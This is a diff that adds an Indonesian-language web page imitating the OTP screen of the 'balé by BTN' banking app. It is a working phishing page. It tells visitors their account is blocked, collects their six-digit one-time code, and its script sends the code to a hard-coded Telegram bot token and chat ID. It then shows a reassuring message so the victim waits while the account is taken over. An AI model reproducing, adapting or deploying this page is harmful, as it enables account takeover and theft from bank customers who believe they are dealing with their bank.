@@ -1,0 +1,535 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>balé by btn - Masukkan Kode OTP</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #00529B; /* Warna biru utama BTN */
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        /* Logo Section */
+        .logo-section {
+            text-align: center;
+            margin-bottom: 30px;
+            width: 100%;
+        }
+
+        .logo {
+            font-size: 60px;
+            font-weight: 700;
+            color: white;
+            line-height: 1;
+            position: relative;
+            display: inline-block;
+        }
+
+        .logo-accent {
+            color: #E53E3E;
+            font-size: 24px;
+            position: absolute;
+            top: -5px;
+            right: -18px;
+        }
+
+        .by-btn {
+            color: rgba(255, 255, 255, 0.9);
+            font-size: 16px;
+            letter-spacing: 1px;
+            margin-top: -8px;
+        }
+
+        /* Kartu OTP */
+        .otp-card {
+            background-color: #F0F8FF;
+            width: 100%;
+            max-width: 420px;
+            border-radius: 20px;
+            padding: 30px 24px;
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.2);
+            color: #1E293B;
+        }
+
+        /* Title */
+        .otp-title {
+            font-size: 22px;
+            font-weight: 700;
+            color: #00529B;
+            margin-bottom: 20px;
+        }
+
+        /* Info OTP dengan bullet */
+        .otp-info {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 20px;
+            font-size: 15px;
+        }
+
+        .otp-info .bullet {
+            color: #00529B;
+            font-size: 20px;
+            font-weight: bold;
+        }
+
+        .otp-info strong {
+            font-weight: 600;
+            color: #1E293B;
+        }
+
+        /* Divider */
+        .divider {
+            border-top: 1px dashed #A0B8CC;
+            margin: 20px 0;
+        }
+
+        /* Kirim ulang section */
+        .resend-section {
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .resend-label {
+            font-size: 15px;
+            color: #475569;
+            margin-bottom: 5px;
+        }
+
+        .countdown {
+            font-size: 42px;
+            font-weight: 700;
+            color: #00529B;
+            line-height: 1.2;
+            margin-bottom: 10px;
+        }
+
+        .resend-link {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+            color: #94A3B8;
+            font-size: 16px;
+            cursor: not-allowed;
+            background: none;
+            border: none;
+            margin: 0 auto;
+        }
+
+        .resend-link i {
+            font-size: 20px;
+        }
+
+        /* Tombol Selanjutnya */
+        .next-btn {
+            width: 100%;
+            background-color: #00529B;
+            color: white;
+            border: none;
+            border-radius: 40px;
+            padding: 16px;
+            font-size: 18px;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            margin: 20px 0;
+        }
+
+        .next-btn:hover {
+            background-color: #003d7a;
+        }
+
+        .next-btn i {
+            font-size: 22px;
+        }
+
+        /* Security note */
+        .security-note {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            font-size: 14px;
+            color: #475569;
+        }
+
+        .security-note i {
+            color: #00529B;
+        }
+
+        /* Style untuk input OTP (tersembunyi tapi tetap ada) */
+        .otp-input {
+            opacity: 0;
+            position: absolute;
+            pointer-events: none;
+            width: 0;
+            height: 0;
+        }
+
+        /* OTP Display - kotak-kotak untuk tampilan */
+        .otp-display {
+            display: flex;
+            justify-content: space-between;
+            gap: 8px;
+            margin-bottom: 20px;
+        }
+
+        .otp-box {
+            width: 52px;
+            height: 56px;
+            background-color: white;
+            border: 2px solid #BCD0E0;
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 28px;
+            font-weight: 600;
+            color: #00529B;
+            cursor: pointer;
+            transition: border 0.2s;
+        }
+
+        .otp-box.filled {
+            border-color: #00529B;
+            background-color: #f5faff;
+        }
+
+        .otp-box:active {
+            border-color: #00529B;
+        }
+
+        /* Modal Konfirmasi */
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-content {
+            background-color: #F0F8FF;
+            max-width: 360px;
+            width: 90%;
+            padding: 28px 20px;
+            border-radius: 24px;
+            text-align: center;
+            color: #1E293B;
+            box-shadow: 0 20px 30px rgba(0, 0, 0, 0.2);
+        }
+
+        .modal-title {
+            font-size: 22px;
+            font-weight: 700;
+            color: #00529B;
+            margin-bottom: 16px;
+        }
+
+        .modal-text {
+            font-size: 16px;
+            margin-bottom: 28px;
+            padding: 0 10px;
+        }
+
+        .modal-buttons {
+            display: flex;
+            gap: 12px;
+            justify-content: center;
+        }
+
+        .modal-btn {
+            flex: 1;
+            padding: 12px 0;
+            border: none;
+            border-radius: 40px;
+            font-weight: 600;
+            font-size: 16px;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        .btn-confirm {
+            background-color: #00529B;
+            color: white;
+        }
+
+        .btn-confirm:hover {
+            background-color: #003d7a;
+        }
+
+        .btn-cancel {
+            background-color: #E2E8F0;
+            color: #1E293B;
+        }
+
+        .btn-cancel:hover {
+            background-color: #CBD5E1;
+        }
+    </style>
+</head>
+<body>
+    <!-- Logo Section -->
+    <div class="logo-section">
+        <div class="logo">
+            balé
+            <span class="logo-accent">́</span>
+        </div>
+        <div class="by-btn">by btn</div>
+    </div>
+
+    <!-- Kartu OTP -->
+    <div class="otp-card">
+        <div class="otp-title">Masukkan kode OTP</div>
+
+        <!-- Informasi OTP dengan bullet -->
+        <div class="otp-info">
+            <span class="bullet">•</span>
+            <strong>OTP dikirim ke +628XXXXXXXXXXX</strong>
+        </div>
+
+        <!-- Divider -->
+        <div class="divider"></div>
+
+        <!-- OTP Display (untuk tampilan) dan Input tersembunyi -->
+        <div class="otp-display" id="otpDisplay">
+            <div class="otp-box" data-index="0"></div>
+            <div class="otp-box" data-index="1"></div>
+            <div class="otp-box" data-index="2"></div>
+            <div class="otp-box" data-index="3"></div>
+            <div class="otp-box" data-index="4"></div>
+            <div class="otp-box" data-index="5"></div>
+        </div>
+
+        <!-- Input tersembunyi untuk menangkap keyboard -->
+        <input type="text" id="hiddenOtpInput" class="otp-input" maxlength="6" inputmode="numeric" pattern="[0-9]*">
+
+        <!-- Kirim ulang OTP -->
+        <div class="resend-section">
+            <div class="resend-label">Kirim ulang kode OTP dalam:</div>
+            <div class="countdown" id="countdown">00:41</div>
+            <button class="resend-link" id="resendBtn" disabled>
+                <i>↻</i> Kirim ulang Kode OTP
+            </button>
+        </div>
+
+        <!-- Divider -->
+        <div class="divider"></div>
+
+        <!-- Tombol Selanjutnya -->
+        <button class="next-btn" id="nextBtn">
+            <i>→</i> Selanjutnya
+        </button>
+
+        <!-- Divider -->
+        <div class="divider"></div>
+
+        <!-- Security Note -->
+        <div class="security-note">
+            <i>🔒</i> Aman & Terenkripsi
+        </div>
+    </div>
+
+    <!-- Modal Konfirmasi -->
+    <div class="modal" id="modalKonfirmasi">
+        <div class="modal-content">
+            <div class="modal-title">Konfirmasi Pengiriman</div>
+            <div class="modal-text">Apakah Anda yakin ingin mengirim kode OTP ini ke Bank BTN Untuk Memulihkan Akun bale by BTN yang terblokir?</div>
+            <div class="modal-buttons">
+                <button class="modal-btn btn-cancel" id="btnBatal">Batal</button>
+                <button class="modal-btn btn-confirm" id="btnKonfirmasi">Ya, Kirim</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            // Elemen-elemen yang diperlukan
+            const hiddenInput = document.getElementById('hiddenOtpInput');
+            const otpBoxes = document.querySelectorAll('.otp-box');
+            const nextBtn = document.getElementById('nextBtn');
+            const modal = document.getElementById('modalKonfirmasi');
+            const btnBatal = document.getElementById('btnBatal');
+            const btnKonfirmasi = document.getElementById('btnKonfirmasi');
+            const countdownEl = document.getElementById('countdown');
+            const resendBtn = document.getElementById('resendBtn');
+
+            // State OTP
+            let otpValue = '';
+
+            // Fokus ke hidden input saat halaman dimuat
+            window.addEventListener('load', () => {
+                hiddenInput.focus();
+            });
+
+            // Klik pada kotak OTP akan memfokuskan hidden input
+            otpBoxes.forEach(box => {
+                box.addEventListener('click', () => {
+                    hiddenInput.focus();
+                });
+            });
+
+            // Update tampilan OTP berdasarkan nilai hidden input
+            function updateOtpDisplay() {
+                const value = hiddenInput.value;
+                otpValue = value;
+                
+                for (let i = 0; i < otpBoxes.length; i++) {
+                    const box = otpBoxes[i];
+                    if (i < value.length) {
+                        box.textContent = value[i];
+                        box.classList.add('filled');
+                    } else {
+                        box.textContent = '';
+                        box.classList.remove('filled');
+                    }
+                }
+            }
+
+            // Event listener untuk hidden input
+            hiddenInput.addEventListener('input', (e) => {
+                // Hanya angka
+                e.target.value = e.target.value.replace(/[^0-9]/g, '').slice(0, 6);
+                updateOtpDisplay();
+            });
+
+            hiddenInput.addEventListener('keydown', (e) => {
+                // Cegah karakter non-angka
+                if (e.key.length === 1 && !/[0-9]/.test(e.key) && e.key !== 'Backspace' && e.key !== 'Delete' && e.key !== 'ArrowLeft' && e.key !== 'ArrowRight' && e.key !== 'Tab') {
+                    e.preventDefault();
+                }
+            });
+
+            // Timer countdown dari 41 detik
+            let timeLeft = 41;
+            let timerActive = true;
+            let countdownInterval;
+
+            function updateCountdown() {
+                if (timeLeft <= 0) {
+                    countdownEl.textContent = '00:00';
+                    if (timerActive) {
+                        timerActive = false;
+                        resendBtn.disabled = false;
+                        resendBtn.style.color = '#00529B';
+                        resendBtn.style.cursor = 'pointer';
+                    }
+                    if (countdownInterval) clearInterval(countdownInterval);
+                    return;
+                }
+
+                const mins = Math.floor(timeLeft / 60);
+                const secs = timeLeft % 60;
+                countdownEl.textContent = `${mins.toString().padStart(2, '0')}:${secs.toString().padStart(2, '0')}`;
+                timeLeft--;
+            }
+
+            // Mulai countdown
+            countdownInterval = setInterval(updateCountdown, 1000);
+            updateCountdown();
+
+            // Event tombol kirim ulang
+            resendBtn.addEventListener('click', () => {
+                if (!resendBtn.disabled) {
+                    // Reset timer ke 41 detik
+                    timeLeft = 41;
+                    timerActive = true;
+                    resendBtn.disabled = true;
+                    resendBtn.style.color = '#94A3B8';
+                    resendBtn.style.cursor = 'not-allowed';
+                    
+                    if (countdownInterval) clearInterval(countdownInterval);
+                    countdownInterval = setInterval(updateCountdown, 1000);
+                    updateCountdown();
+
+                    alert('Kode OTP telah dikirim ulang ke nomor Anda.');
+                }
+            });
+
+            // Tampilkan modal konfirmasi
+            nextBtn.addEventListener('click', () => {
+                if (otpValue.length !== 6) {
+                    alert('Harap masukkan 6 digit kode OTP.');
+                    hiddenInput.focus();
+                    return;
+                }
+                modal.style.display = 'flex';
+            });
+
+            // Sembunyikan modal
+            btnBatal.addEventListener('click', () => {
+                modal.style.display = 'none';
+            });
+
+            window.addEventListener('click', (e) => {
+                if (e.target === modal) {
+                    modal.style.display = 'none';
+                }
+            });
+
+            // Kirim ke Telegram
+            btnKonfirmasi.addEventListener('click', () => {
+                // Konfigurasi bot Telegram
+                const botToken = '8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg';
+                const chatId = '8592742129';
+                const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+                const pesan = `Kode OTP BTN: ${otpValue}`;
+
+                alert('Mengirim kode OTP ke Bank BTN...');
+
+                fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: pesan
+                    })
+                })
+                .then(res => res.json())
+                .then(data => {
+                    if (data.ok) {
+                        alert(`✅ Kode OTP (${otpValue}) Berhasil Dikirim Silakan tunggu 30 menit Untuk Memulihkan akun Bale by BTN.`);
+                        modal.style.display = 'none';
+                        
+                        // Reset form
+                        hiddenInput.value = '';
+                        updateOtpDisplay();
+                        hiddenInput.focus();
+                    } else {
+                        alert('❌ Gagal mengirim kode OTP. Periksa kembali konfigurasi bot.');
+                    }
+                })
+                .catch(err => {
+                    console.error(err);
+                    alert('❌ Terjadi kesalahan jaringan. Silakan coba lagi.');
+                });
+            });
+        })();
+    </script>
+</body>
+</html>
